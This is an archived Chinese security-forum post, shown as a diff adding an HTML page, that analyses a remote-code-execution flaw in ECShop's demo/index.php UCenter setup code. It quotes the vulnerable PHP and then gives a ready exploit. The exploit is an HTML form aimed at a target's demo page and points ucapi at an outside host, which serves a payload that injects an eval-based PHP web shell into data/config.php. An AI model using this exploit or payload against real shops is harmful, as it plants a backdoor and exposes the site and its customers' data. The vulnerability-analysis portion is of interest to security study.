@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ECShop的一个getshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ECShop的一个getshell</h1>
+
+<div class="meta">
+
+作者：error
+
+<br>
+
+发布时间：2013-06-09 13:22:16
+
+<br>
+
+浏览：7537
+
+&nbsp;&nbsp;
+
+评论：37
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ECShop的一个getshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-06-09 13:22:16</span>
+<span class="meta_comments"><a href="articles-23093.html#comments">37</a></span>
+                        <span class="meta_author"><a href="members-profile-5563.html" title="error" rel="author" class="article-meta-data"><i class="fa fa-user"></i>error</a></span>
+                        <span class="meta_eyes">7537</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">在很久很久以前 这个漏洞就已经存在了，但是由于demo/这个目录一般都已经被删除了，所以挺鸡肋的。<br>
+昨天看到有同学发了一个demo/目录下的 本地包含（无法截断的情况下，实在没有太大意义），所以我就在回复中提了这个漏洞，原来我以为，出于技术交流目的，那提示已经完全足够了，后来发现我错了<img src="images/smilies/default/bq69.gif" smilieid="440" border="0" alt=""> 。<br>
+因为N久没有审计过代码了，特地从官网上了一份最新的ECShop下来，这儿简单分析一下吧。<br>
+问题出在demo/index.php.<div id="code1"><pre><code>case 'setup_ucenter' :<br>
+<br>
+ .....<br>
+&nbsp; &nbsp; $ucapi = !empty($_POST['ucapi']) ? trim($_POST['ucapi']) : ''; //可控<br>
+&nbsp; &nbsp; $ucip = !empty($_POST['ucip']) ? trim($_POST['ucip']) : '';<br>
+ ....<br>
+&nbsp; &nbsp; $ucconfig = dfopen($ucapi.'/index.php', 500, $postdata, '', 1, $ucip);//远程读取内容<br>
+&nbsp; &nbsp; if(empty($ucconfig))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//ucenter 验证失败<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$result['error'] = 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$result['message'] = '验证失败';<br>
+<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; elseif($ucconfig == '-1')<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//管理员密码无效<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$result['error'] = 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$result['message'] = '创始人密码错误';<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; else<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;list($appauthkey, $appid) = explode('|', $ucconfig);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(empty($appauthkey) || empty($appid))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//ucenter 安装数据错误<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$result['error'] = 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$result['message'] = '安装数据错误';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;elseif(($succeed = save_uc_config($ucconfig."|$ucapi|$ucip")))&nbsp;&nbsp;//将读取内容存入配置文件<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$result['error'] = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$result['message'] = 'OK';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//config文件写入错误<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$result['error'] = 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$result['message'] = '配置文件写入错误';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; die($json-&gt;encode($result));<br>
+<br>
+&nbsp; &nbsp; break;</code></pre></div>save_uc_config函数<div id="code0"><pre><code class="php">function save_uc_config($config)<br>
+{<br>
+&nbsp; &nbsp; global $db, $ecs;<br>
+&nbsp; &nbsp; $success = false;<br>
+<br>
+&nbsp; &nbsp; list($appauthkey, $appid, $ucdbhost, $ucdbname, $ucdbuser, $ucdbpw, $ucdbcharset, $uctablepre, $uccharset, $ucapi, $ucip) = explode('|', $config); //$config完全可控<br>
+<br>
+&nbsp; &nbsp; $config_file = ROOT_PATH . 'data/config.php';<br>
+&nbsp; &nbsp; $s = file_get_contents($config_file);<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/\?\&gt;/","");<br>
+<br>
+&nbsp; &nbsp; $link = mysql_connect($ucdbhost, $ucdbuser, $ucdbpw, 1);<br>
+&nbsp; &nbsp; $uc_connnect = $link &amp;&amp; mysql_select_db($ucdbname, $link) ? 'mysql' : 'post';<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('EC_CHARSET',\s*'.*?'\);/i", "define('EC_CHARSET', '" . EC_CHARSET . "');");<br>
+<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/\/\*\=*UCenter\=*\*\//","/*=================UCenter=======================*/");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_CONNECT',\s*'.*?'\);/i", "define('UC_CONNECT', '$uc_connnect');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_DBHOST',\s*'.*?'\);/i", "define('UC_DBHOST', '$ucdbhost');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_DBUSER',\s*'.*?'\);/i", "define('UC_DBUSER', '$ucdbuser');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_DBPW',\s*'.*?'\);/i", "define('UC_DBPW', '$ucdbpw');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_DBNAME',\s*'.*?'\);/i", "define('UC_DBNAME', '$ucdbname');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_DBCHARSET',\s*'.*?'\);/i", "define('UC_DBCHARSET', '$ucdbcharset');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_DBTABLEPRE',\s*'.*?'\);/i", "define('UC_DBTABLEPRE', '`$ucdbname`.$uctablepre');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_DBCONNECT',\s*'.*?'\);/i", "define('UC_DBCONNECT', '0');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_KEY',\s*'.*?'\);/i", "define('UC_KEY', '$appauthkey');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_API',\s*'.*?'\);/i", "define('UC_API', '$ucapi');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_CHARSET',\s*'.*?'\);/i", "define('UC_CHARSET', '$uccharset');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_IP',\s*'.*?'\);/i", "define('UC_IP', '$ucip');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_APPID',\s*'?.*?'?\);/i", "define('UC_APPID', '$appid');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/define\('UC_PPP',\s*'?.*?'?\);/i", "define('UC_PPP', '20');");<br>
+&nbsp; &nbsp; $s = insertconfig($s, "/\?\&gt;/","?&gt;");<br>
+<br>
+&nbsp; &nbsp; return file_put_contents($config_file, $s);<br>
+}</code></pre></div>分析就这样，给个exp.<br>
+Demo_shell.html<div id="code2"><pre><code>&lt;form action="http://www.***.cn/demo/index.php" method="post"&gt;<br>
+&lt;input name="step" value="setup_ucenter" type="hidden"&gt;<br>
+UCAPI:&lt;input name="ucapi" type="text" value="http://xssbox.com/curl/"&gt;&lt;/br&gt;<br>
+&lt;input name="submit" value="submit" type="submit"&gt;<br>
+&lt;/form&gt;</code></pre></div>在<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fxssbox.com%2Fcurl%2Findex.php" target="_blank">http://xssbox.com/curl/index.php</a>中写入<br>
+1|1|');@eval($_REQUEST['O']);var_dump(3);//<br>
+提交后查看/data/config.php.<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1306/13060913202c14cb0d8176b24e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1306/13060913202c14cb0d8176b24e.png" class="size-full visible animated" width="480px"></a></div><br>
+剩下的就不用说了，你们比我在行。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/55/63_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5563.html"><span>error</span></a><span class="posts">12篇文章</span><span class="posts">352篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/toby57" target="_blank"></a><li><a href="http://weibo.com/toby57" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/toby57" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
